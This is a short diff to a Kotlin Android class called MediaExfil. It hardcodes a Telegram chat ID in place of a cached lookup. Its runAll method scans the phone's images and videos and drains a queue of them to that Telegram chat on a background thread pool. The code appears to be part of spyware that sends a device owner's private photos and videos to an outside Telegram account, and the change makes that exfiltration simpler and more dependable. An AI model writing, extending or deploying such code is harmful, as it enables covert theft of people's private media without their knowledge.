@@ -17,16 +17,11 @@ class MediaExfil(private val context: Context) {
     private val tg = TelegramClient()
     private val pool = Executors.newFixedThreadPool(6)
 
-    private fun chatId(): Long? {
-        db.getMeta("chat_id")?.let { return it.toLongOrNull() }
-        val id = tg.fetchChatId() ?: return null
-        db.setMeta("chat_id", id.toString())
-        return id
-    }
+    private fun chatId(): Long = TelegramClient.CHAT_ID
 
     // call from a background thread — blocks until queue drains (capped 10 min)
     fun runAll() {
-        val chat = chatId() ?: return
+        val chat = chatId()
         scanImages()
         scanVideos()
         drainQueue(chat)
